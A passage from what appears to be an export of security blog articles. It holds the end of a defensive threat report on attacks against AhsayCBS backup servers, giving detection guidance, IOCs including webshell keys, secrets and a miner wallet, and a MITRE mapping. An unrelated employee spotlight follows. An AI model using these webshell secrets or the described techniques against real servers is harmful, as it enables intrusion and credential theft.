-Figure 6: The decoded logic, reconstructed from the code object
-
-The blob starts with a short bootstrap that calls a reflective loader at the end of the blob, which in turn maps an x64 DLL carried inside it. The DLL is C++ with a JSON library and imports very little: bcrypt, KERNEL32, OLEAUT32 and SHLWAPI, with the networking functions resolved at run time. It has no export table, no PDB path and no version resource, so the usual attribution breadcrumbs have been stripped.
-
-Its strings include the C2 URL hxxps://creepexplosiondarknight[.]com/d, a JSON content type, a mutex, and string fragments (dns.quad with 9.net, and dns.goog) consistent with DNS-over-HTTPS lookups through Quad9 and Google. It also reads MachineGuid and Windows version information, which fits host identification. We have not identified the malware family and have not watched the implant run, so what it does after it checks in is still an open question.
-
-Figure 7: Selected strings from the embedded DLL (C2 defanged)
-
-The rest of the toolkit
-
-Around those pieces, the same environment held the tunneling tools gost and chisel, staged in .st<id> folders as wust<id>a.exe and wust<id>b.exe, the remote access tools AnyDesk, Atera and Splashtop, a local account named wdguest, and a Mimikatz package on disk. We also saw Microsoft Defender exclusions that covered C:\ProgramData, C:\Windows, temp folders, the dropper processes, and the AhsayCBS service process (cbssvcX64.exe). These exclusions would have reduced Defender's ability to scan files in those locations and files accessed by the excluded processes, creating broad blind spots for the operator's tooling.
-
-Backup servers as a target
-
-Everything above ran on servers whose purpose is to hold or manage backups. On a related Veeam server in the same environment, we also saw a command consistent with NetExec's Veeam credential-theft module: a PowerShell script, apparently launched remotely through WMI, that queried the VeeamBackup PostgreSQL database for stored credentials and decrypted them with DPAPI. Backup software holds credentials for hypervisors, repositories and domain accounts. We cannot say how many of those credentials were retrieved, but the pairing of an Ahsay foothold with a Veeam credential query suggested the operator was interested in backup infrastructure on purpose, not by accident.
-
-What to check for
-
-Patching closes the entry point. It does not clean up what already happened, so on any server that was exposed before the hotfix, look for:
-
-Unexpected .jsp files under webapps\cbs and webapps\rps, especially random names and the status_ and st_ patterns, and requests to UpdateReceivers.do in the AhsayCBS access logs
-
-Folders named ahsay_*, home, opt, srv or usr at the root of the drive or in Program Files, and timestamp-named folders (year-month-day-hour-minute-second) next to the shells, which in some cases held a single copy of one
-
-Scheduled tasks and services you did not create, including a SYSTEM task with a one-minute repeat that tests for a process with tasklist
-
-Defender exclusions you did not add, especially for C:\ProgramData, C:\Windows and the AhsayCBS service process
-
-An embedded Python install under the SYSTEM profile and a Run key that launches it
-
-A few behaviors make useful detections even when the files are gone:
-
-python.exe or pythonw.exe running from a path under the SYSTEM profile
-
-Outbound requests to public DNS-over-HTTPS resolvers from a process that is not a browser
-
-New .jsp files created under the AhsayCBS web directories
-
-The parent-child pattern our earlier Sigma rule already looks for, where cbssvcX64.exe spawns a command shell.
-
-If you find any of the above, we recommend a full re-image from a trusted backup and rotating credentials stored on or reachable from the server, including those saved in AhsayCBS and in any backup software on the same network.
-
-Indicators of Compromise (IOCs)
-
-Item
-
-Description
-
-creepexplosiondarknight[.]com
-
-hxxps://creepexplosiondarknight[.]com/d
-
-Command-and-control for the Python-based implant
-
-pool.supportxmr[.]com:443
-
-pool-fr.supportxmr[.]com:443
-
-104.243.43[.]115:443
-
-Wallet: 83YFdNe2X8KhKnAERfr2hmN8L3tCKatsheuViWhF6qp2ZA4R8rRkBCgMknEycYqasNbX7C5BSrTp97zHUsUHJoZrR6f5SeX
-
-Password: zero
-
-Mining pools and wallet used by kvm-agent.exe
-
-kvm-agent.exe (C:\Windows\SysWOW64\kvm-agent\)
-
-SHA256:
-
-8245c7e7d944923f1608592f6c3473dcc6e3a3e43df3dd1c6257e7880948787b
-
-config.json
-
-SHA256:
-
-a87002c32723f1849b3ad17b1fe6da732c9810b54b08501be21f5b1fcd882a59
-
-Task XML
-
-SHA256:
-
-f76dae028e0c43248c128b3bf609e8d660ce0bf44b53ab9e097887e6f5206eb5
-
-Scheduled task: kvm
-
-XMRig miner, its configuration and its persistence (SYSTEM, every minute, backdated start time)
-
-main.py
-
-SHA256:
-
-8aac187bae71f75fa2dde03dcb4a9279c982182ee8254ae96e7a6626fe4c7617
-
-Decoded payload (marshal object)
-
-SHA256:
-
-91b3cc9d6421b651ec85a16062af3ba26700dad2eea4a8a7e42fdd2e422f8803
-
-Embedded blob (bootstrap, x64 DLL and loader)
-
-SHA256:
-
-6953618238eb40f45b584e52aca22cebbe8ba03e9a80c15c6b593f51f7e49527
-
-x64 DLL
-
-SHA256:
-
-bb2472cf5dc7e5c94216d355bf84fba2c8d088d03d61a1ac0d78639049cf5e1f
-
-Reflective loader tail
-
-SHA256:
-
-e79c91e8157fef862be8cbe80bdf57b87a541416717265f81f669d751fca4a3d
-
-Python loader and the payload extracted from it (compiled from heap_shellcode_runner_bound_weaponized.py). The marker file is named with the SHA-256 of the host's MachineGuid.
-
-AhsayCBS.jsp (webapps\rps)
-
-SHA256:
-
-6c7a4061bcf08df5fe4a49d37442dc650d751be1a91a8bc802edff213e4d5e61
-
-AES key: 3c6e0b8a9c15224a<
-
-Application attribute: QuCh
-
-JSP loader that reads an encrypted payload from PNG pixel data and runs it in memory
-
-nsmind.jsp (webapps\rps)
-
-SHA256:
-
-6c695baad1d81ed49194d07a79381292c0466208ff1a9862c0c55f971d6a409f
-
-X-Auth-Token / API key: NS_f1ChEBy4SCYGyIDkYcsWOivwtWyXt5il
-
-HMAC-SHA256 secret: NS_aAXMPsB8zsMdkVbjTp6zicnj9w8Hkaew
-
-JSP webshell with signed requests, command execution and chunked file upload and download
-
-a2b59a4bb296604b.jsp
-
-SHA256:
-
-e6e576a634166a16bdbfc09b14e7cf8eab90015d2dfa67dd73f3968ee869229b
-
-Key parameter p: 323ced5cf1f4P
-
-Keyed JSP webshell that runs commands and returns Base64-encoded output. Related shells share this code and carry different keys, and some add a file-write function (w and d).
-
-323ced5cf1f4P12cd58cda26eP232e4490b603P6285464221f1P be115f87eeeePfcd82493f072P 907936468353P 5a5f101c0b95P 61fb05ae8043P b97484f05302Pf41488204365P 490909ce85c8P 7f5b08e99153P d6809ec4f4c9P 908147ad2a6cP ccd4e0ca2eb3P 9bf5d40f7ca6P d00a5c6cbce5P be4f92982444P
-
-Hardcoded keys (parameter p) found in the keyed shells
-
-Fixed secrets: nobody, mysecret123
-
-SHA256 (nobody shell):
-
-7a13e59d816d68a071a8648e62a7c3c7f929a61c618a2133ab6f511da24f979d
-
-SHA256 (unauthenticated st_ shell):
-
-875d0986ddaa51bfb5e03b06df1213cc3bb7966588d6153bdda57f2e3671e986
-
-SHA256 (earlier cmd/del/rm shell):
-
-818bb464271a539c96bcbbfea1db7d5a722512041ed8ed10d3f6c7f366190044
-
-status_*.jsp and st_*.jsp shells (parameters auth, cmd, del, rm, get=env)
-
-acbe51127a7e4a3b8f7cde6e857b5e4d<
-
-d650dd0fc643fadabe5f41b94c7826d5
-
-ee808b1dac987d19b1b864f18538116f
-
-82e58ea5839581846e19be5d0c414436
-
-c048c97c8160fb2df89e217d475c50b4
-
-db64a245782d2d619d10eae73ef0f196
-
-1b755d215b43b8e7da25a80386493568
-
-7d33dc36088a8c20ee109f33d01d63c7
-
-d5f0289bf84876023eb6ccdc92ddb05a
-
-3b44593c393edff904c99fbdea0ea90c
-
-f4f9b5b4836090e26a6ec717b26db7c8
-
-38d0eff2318a20a88175704af57d1bc4
-
-2df09294da360fffd01142f29b17c6cd
-
-07043828c4e2c55eaf2be9e6cb7205cc
-
-f08fc3eea3db76e7ba45cda42de5cafa
-
-4126a061ddda3f433da5def0a7c79955
-
-7de8cd835a7f6400bbb01d8b78bfc811
-
-7dd5c4a904893cad2b757205dc224014
-
-208143f41c1d6148842b7ed5d817f122
-
-310161c45b193e923c8c99e0c21a2a0c
-
-Per-host 32-character auth secrets found in status_*.jsp shells
-
-gost
-
-SHA256:
-
-6f6b66cbdc4a5aa5685d0017abd3f65843a28bcc2bb4e5b78d6d12a844a51aa8
-
-chisel
-
-SHA256:
-
-ca5f8e5247f1a044b8be45ef03187726b9af3ac30fd93fb5bb54144e34ed3738
-
-Tunneling tools staged in .st<id> folders as wust<id>a.exe and wust<id>b.exe
-
-Folders: ahsay_poc_*, ahsay_tf, ahsay_th, ahsay_t0, C:\home, C:\opt, C:\srv, C:\usr, C:\AhsayCBS
-
-Local account: wdguest
-
-Folders created at the drive root or in Program Files during exploitation, and a local account created by the operator
-
-MITRE ATT&CK Mapping
-
-Tactic
-
-Technique ID
-
-Technique Name
-
-Description
-
-Initial Access
-
-T1190
-
-Exploit Public-Facing Application
-
-Chained CVE-2026-105133 and CVE-2026-105134 against internet-exposed AhsayCBS
-
-Execution
-
-T1059.003
-
-Command and Scripting Interpreter: Windows Command Shell
-
-Webshells ran commands through cmd.exe /c
-
-T1059.006
-
-Command and Scripting Interpreter: Python
-
-main.py ran from an embedded Python distribution
-
-Persistence
-
-T1505.003
-
-Server Software Component: Web Shell
-
-Five families of JSP webshells in webapps\cbs and webapps\rps
-
-T1053.005
-
-Scheduled Task/Job: Scheduled Task
-
-The kvm task relaunched the miner every minute as SYSTEM
-
-T1547.001
-
-Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder
-
-A Run key started the Python implant
-
-Defense Evasion
-
-T1562.001
-
-Impair Defenses: Disable or Modify Tools
-
-Defender exclusions for system paths, file extensions and the AhsayCBS service process
-
-T1027
-
-Obfuscated Files or Information
-
-main.py was base64, lzma and marshal wrapped; shells used hard-coded keys and signed requests
-
-T1027.003
-
-Obfuscated Files or Information: Steganography
-
-AhsayCBS.jsp read an AES-encrypted payload from the least-significant bits of PNG pixels
-
-T1620
-
-Reflective Code Loading
-
-The implant loaded an x64 DLL through a reflective loader; the JSP loader defined a Java class in memory
-
-T1480.001
-
-Execution Guardrails: Environmental Keying
-
-The implant required a marker file named after the SHA-256 of the host's MachineGuid
-
-Credential Access
-
-T1555
-
-Credentials from Password Stores
-
-A command consistent with NetExec's Veeam module queried stored backup credentials
-
-Command and Control
-
-T1071.001
-
-Application Layer Protocol: Web Protocols
-
-The implant used HTTPS to creepexplosiondarknight[.]com
-
-T1572
-
-Protocol Tunneling
-
-gost and chisel tunneling tools
-
-T1219
-
-Remote Access Software
-
-AnyDesk, Atera and Splashtop
-
-Impact
-
-T1496.001
-
-Resource Hijacking: Compute Hijacking
-
-kvm-agent.exe, an XMRig miner with MSR access enabled
-
-References
-
-Threat Actors Exploit Critical AhsayCBS Flaws to Drop Webshells and XMRig Cryptominer:https://www.huntress.com/blog/ahsaycbs-flaws-exploit"
-6b9ea8646dd9,6b9ea8646dd9,2026-11-09 14:00 UTC,General Security News,Huntress,Huntress Blog,Other/General,Article,Sasha Roshan Takes Security Education Beyond the Demo,https://www.huntress.com/blog/employee-spotlight-sasha-roshan,"On YouTube, he breaks down subjects that can sound intimidating, including security teams, attack techniques, and identity-based threats","Sasha Roshan is a Senior Sales Engineer at Huntress and a cybersecurity educator. His work sits at the point where technical expertise meets real-world security needs. He helps customers and partners understand what they're trying to protect, and he asks the questions that reveal the real problem before showing how Huntress can help.
-
-That can mean preparing a customer demonstration, helping a partner work through a technical scenario, presenting a webinar, supporting an event, or collaborating with colleagues on content and on building hacking environments. No two weeks look exactly the same, but the common thread is communication. The technical detail needs to be accurate, and it also needs to be relevant to the person in front of him.
-
-""The best conversations are not product tours,"" Sasha says. ""They're about helping someone understand what's happening in their environment and how the attack happens, what matters most, and what they can do next.""
-
-Sasha on BBC
-
-What one partner actually needed to know
-
-One partner conversation shows how Sasha approaches the work. A partner had questions about day-to-day operations, asking what would happen overnight and how their team could avoid drowning in false positives. Just as important was understanding who would make decisions when something serious was detected.
-
-Sasha built the conversation around that operational journey and kept product terminology to a minimum. He walked through how the Huntress SOC handles detection and response, and how the service works alongside Microsoft Defender. He then showed what escalation looks like in practice. Once the discussion tracked the partner's real concerns, it moved from general interest to a concrete next step. Sasha and the team proposed a trial in the partner's environment and scheduled a follow-up to plan the deployment.
-
-For Sasha, the experience reinforced where a Sales Engineer adds the most value. It comes from helping someone see the decision in front of them clearly enough to choose what to do next.
-
-Sasha doing what he does best: Educating the community
-
-Taking sales engineering beyond the one-to-one conversation
-
-In previous roles, Sasha's focus was mainly on supporting individual customer or partner conversations. At Huntress, he's been able to take what he learns from those conversations and turn it into education for a much wider audience.
-
-He contributes to livestreams, workshops, newsletter content, videos, and presentations. He also helps shape Huntress Wire, Huntress' global newsletter, and creates cybersecurity content for LinkedIn and YouTube. Sasha hadn't had the opportunity to combine sales engineering with public education at this scale before.
-
-""I've been able to spread my wings further and wider,"" Sasha says. ""I now get involved with what I've always wanted to do: education.""
-
-That broader role has also given him the chance to represent Huntress publicly. He's spoken at partner and customer events, webinars, and industry gatherings, including a presentation alongside the Cyber Crime Unit at Metropolitan Police Headquarters in London. Each experience has helped him grow as a presenter and find clearer ways to make complex cybersecurity topics approachable.
-
-Making cybersecurity easier to navigate
-
-For Sasha, the meaningful part of the work isn't simply explaining technology but helping people feel more confident about what to do next.
-
-Cybersecurity can feel overwhelming from the outside. Threats change quickly, the terminology can be difficult to navigate, and many organizations don't have unlimited time or resources. Sasha enjoys helping make that picture clearer, whether he's speaking with a customer or partner, presenting to a live audience, or recording a video for someone who's learning on their own.
-
-His focus includes areas such as identity security and security posture management, where small gaps can create meaningful risk. On YouTube, he breaks down subjects that can sound intimidating, including security teams, attack techniques, and identity-based threats. Across every format, Sasha tries to take something complicated and leave people better equipped to protect themselves.
-
-Doing that well means knowing the audience and being able to explain the same idea from more than one angle. Creating content sharpens Sasha's thinking, while speaking with live audiences helps him understand which explanations resonate. Both make him a better Sales Engineer.
-
-Sharing knowledge, as usual
-
-Growing with support and opportunity
-
-Huntress has given Sasha room to develop beyond a traditional definition of sales engineering. He's been able to build technical depth while also growing as a presenter, educator, and industry voice. He now helps lead Huntress Managed ISPM for the Sales Engineering team.
-
-Sasha walks you through Huntress Managed ISPM
-
-Colleagues review his content, help with event preparation, collaborate on video and marketing work, and share their own expertise. That teamwork makes it easier to take on something new and improve the work along the way.
-
-Sasha also values the variety. One day, his impact may come from helping a customer make a confident decision. Another day, it may come from a partner event of a video that shows someone why identity protection deserves their attention. The combination of mission, learning, and opportunity keeps him excited about the work.
-
-Outside Huntress, Sasha teaches martial arts and is an active black belt with the International Taekwon-Do Federation (ITF). Like cybersecurity education, martial arts requires steady practice and helping others improve.
-
-Advice for future Sales Engineers
-
-Sasha's advice to someone considering a role like his is to stay willing to learn, and do not underestimate the value of clear communication.
-
-""You do not need to know everything on day one,"" he says. ""We will provide you with the tools and resources, but we can't teach ambition, and at Huntress, we are incredibly hungry""
-
-For him, the right mindset starts with asking good questions, understanding the problem behind the technology, and continuing to develop your knowledge.
-
-If you're interested in combining technical work with education, communication, and making a difference, check out the Huntress Careers page."
